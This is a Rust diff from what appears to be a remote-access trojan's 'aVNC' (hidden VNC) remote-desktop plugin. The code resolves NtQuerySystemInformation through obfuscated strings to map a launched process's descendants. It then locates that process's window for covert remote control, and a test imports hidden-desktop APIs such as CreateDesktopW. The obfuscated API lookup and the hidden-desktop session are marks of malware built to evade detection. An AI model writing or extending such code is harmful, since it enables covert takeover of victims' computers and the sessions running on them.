-        let err_msg = format!("aVNC Error: Target application window not found (PID={:?}, exe={:?})", target_pid, target_exe);
-        tracing::error!("{}", err_msg);
-        let error_resp = RemoteDesktopResponse::Error { message: err_msg };
-        if let Ok(encoded) = bincode::serialize(&error_resp) {
-            let _ = tx.blocking_send(ClientResponse {
-                origin_plugin_id: shared::protocol::command::PLUGIN_REMOTE_DESKTOP,
-                status: ResponseStatus::Error,
-                message: None,
-                data: Some(encoded),
-            });
-        }
-        return Ok(None);
+    Ok((pi.dwProcessId, avnc_profile_dir))
+}
+
+
+
+#[cfg(windows)]
+pub fn build_descendant_set(target_pid: u32) -> std::collections::HashSet<u32> {
+    use std::collections::{HashSet, HashMap, VecDeque};
+    use std::ffi::c_void;
+    
+    let mut valid_pids = HashSet::new();
+    valid_pids.insert(target_pid);
+    
+    // Define types directly to avoid winapi/ntapi private export issues
+    type NTSTATUS = i32;
+    type SYSTEM_INFORMATION_CLASS = u32;
+    const STATUS_INFO_LENGTH_MISMATCH: NTSTATUS = 0xC0000004_u32 as i32;
+
+    const SYSTEM_PROCESS_INFORMATION: SYSTEM_INFORMATION_CLASS = 5;
+    
+    #[repr(C)]
+    struct SYSTEM_PROCESS_INFORMATION_STRUCT {
+        next_entry_offset: u32,
+        number_of_threads: u32,
+        working_set_private_size: i64,
+        hard_fault_count: u32,
+        number_of_threads_high_watermark: u32,
+        cycle_time: u64,
+        create_time: i64,
+        user_time: i64,
+        kernel_time: i64,
+        image_name_length: u16,
+        image_name_maximum_length: u16,
+        image_name_buffer: *mut u16,
+        base_priority: i32,
+        unique_process_id: usize,
+        inherited_from_unique_process_id: usize,
+        handle_count: u32,
+        session_id: u32,
+        unique_process_key: usize,
     }
 
-    Ok(target_hwnd.map(|hwnd| (hwnd, target_exe)))
+    unsafe {
+        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
+        let ntdll = windows::Win32::System::LibraryLoader::GetModuleHandleW(windows::core::PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
+        if ntdll.is_invalid() {
+            return valid_pids;
+        }
+
+        let func_name = std::ffi::CString::new(obf_macro::obf!("NtQuerySystemInformation").as_str()).unwrap();
+        let nt_query_system_information_ptr = windows::Win32::System::LibraryLoader::GetProcAddress(ntdll, windows::core::PCSTR(func_name.as_ptr() as *const u8));
+        
+        if let Some(ptr) = nt_query_system_information_ptr {
+            let nt_query_system_information: extern "system" fn(
+                SYSTEM_INFORMATION_CLASS,
+                *mut c_void,
+                u32,
+                *mut u32,
+            ) -> NTSTATUS = std::mem::transmute(ptr);
+
+            let mut buffer_size: u32 = 0;
+            let mut status = nt_query_system_information(SYSTEM_PROCESS_INFORMATION, std::ptr::null_mut(), 0, &mut buffer_size);
+            
+            if status == STATUS_INFO_LENGTH_MISMATCH {
+                let mut buffer: Vec<u8> = vec![0; buffer_size as usize];
+                status = nt_query_system_information(SYSTEM_PROCESS_INFORMATION, buffer.as_mut_ptr() as *mut c_void, buffer_size, &mut buffer_size);
+                
+                if status >= 0 { // NT_SUCCESS
+                    let mut tree: HashMap<u32, Vec<u32>> = HashMap::new();
+                    let mut offset = 0;
+                    
+                    loop {
+                        let process_info = &*(buffer.as_ptr().add(offset) as *const SYSTEM_PROCESS_INFORMATION_STRUCT);
+                        let pid = process_info.unique_process_id as u32;
+                        let ppid = process_info.inherited_from_unique_process_id as u32;
+                        
+                        tree.entry(ppid).or_default().push(pid);
+                        
+                        if process_info.next_entry_offset == 0 {
+                            break;
+                        }
+                        offset += process_info.next_entry_offset as usize;
+                    }
+                    
+                    // BFS to find all descendants in O(N)
+                    let mut queue = VecDeque::new();
+                    queue.push_back(target_pid);
+                    
+                    while let Some(current_pid) = queue.pop_front() {
+                        if let Some(children) = tree.get(&current_pid) {
+                            for &child_pid in children {
+                                if valid_pids.insert(child_pid) {
+                                    queue.push_back(child_pid);
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+    valid_pids
 }
 
 #[cfg(windows)]
-pub fn enforce_isolation(
-    target_pid: Option<u32>,
-    target_exe: &Option<String>,
-    sys: &mut sysinfo::System,
-    taskbar: &Option<ITaskbarList>,
-    action_width: u32,
-    action_height: u32,
-) {
-    sys.refresh_processes();
-    let mut ctx = IsolationContext {
-        target_pid,
-        target_exe: target_exe.clone(),
-        sys,
-        taskbar: taskbar.clone(),
-        found_main_hwnd: None,
-        target_width: action_width,
-        target_height: action_height,
-    };
-    unsafe {
-        let _ = windows::Win32::UI::WindowsAndMessaging::EnumWindows(
-            Some(isolate_windows_callback),
-            LPARAM(&mut ctx as *mut IsolationContext as isize),
-        );
-    }
+struct EnumState {
+    valid_pids: std::collections::HashSet<u32>,
+    found_hwnd: Option<windows::Win32::Foundation::HWND>,
 }
 
+#[cfg(windows)]
+pub fn find_avnc_window(target_pid: Option<u32>) -> Option<windows::Win32::Foundation::HWND> {
+    use windows::Win32::Foundation::{HWND, LPARAM, BOOL, TRUE};
+    use windows::Win32::UI::WindowsAndMessaging::{EnumWindows, IsWindowVisible, GetWindowTextLengthW, GetWindowThreadProcessId};
+
+    let valid_pids = if let Some(pid) = target_pid {
+        build_descendant_set(pid)
+    } else {
+        std::collections::HashSet::new()
+    };
+
+    let mut state = EnumState {
+        valid_pids,
+        found_hwnd: None,
+    };
+
+    unsafe extern "system" fn enum_func(hwnd: HWND, lparam: LPARAM) -> BOOL {
+        let state = unsafe { &mut *(lparam.0 as *mut EnumState) };
+        unsafe {
+            if IsWindowVisible(hwnd).as_bool() && GetWindowTextLengthW(hwnd) > 0 {
+                let mut rect = windows::Win32::Foundation::RECT::default();
+                let _ = windows::Win32::UI::WindowsAndMessaging::GetWindowRect(hwnd, &mut rect);
+                if (rect.right - rect.left) > 100 && (rect.bottom - rect.top) > 100 {
+                    if !state.valid_pids.is_empty() {
+                        let mut pid = 0;
+                        let _ = GetWindowThreadProcessId(hwnd, Some(&mut pid));
+                        if !state.valid_pids.contains(&pid) {
+                            return TRUE; // Continue enumerating
+                        }
+                    }
+                    
+                    state.found_hwnd = Some(hwnd);
+                    return BOOL(0); // Stop enumerating
+                }
+            }
+        }
+        TRUE
+    }
+
+    unsafe {
+        let _ = EnumWindows(Some(enum_func), LPARAM(&mut state as *mut _ as isize));
+    }
+    
+    state.found_hwnd
+}
+
+#[cfg(windows)]
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -674,5 +721,16 @@ mod tests {
         let (prog, args) = parse_command_line(r#"C:\MySpace\app.exe --my-arg="some spaced arg""#);
         assert_eq!(prog, r#"C:\MySpace\app.exe"#);
         assert_eq!(args, vec![r#"--my-arg=some spaced arg"#.to_string()]);
+    }
+
+    #[cfg(windows)]
+    #[test]
+    fn test_windows_imports() {
+        use windows::Win32::System::StationsAndDesktops::{HDESK, CreateDesktopW, SetThreadDesktop, CloseDesktop, DESKTOP_ALL_ACCESS};
+        use windows::Win32::System::Threading::{CreateProcessW, STARTUPINFOW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS};
+        use windows::core::{PCWSTR, HSTRING};
+        let _hdesk = HDESK(0);
+        let _si = STARTUPINFOW::default();
+        let _pi = PROCESS_INFORMATION::default();
     }
 }
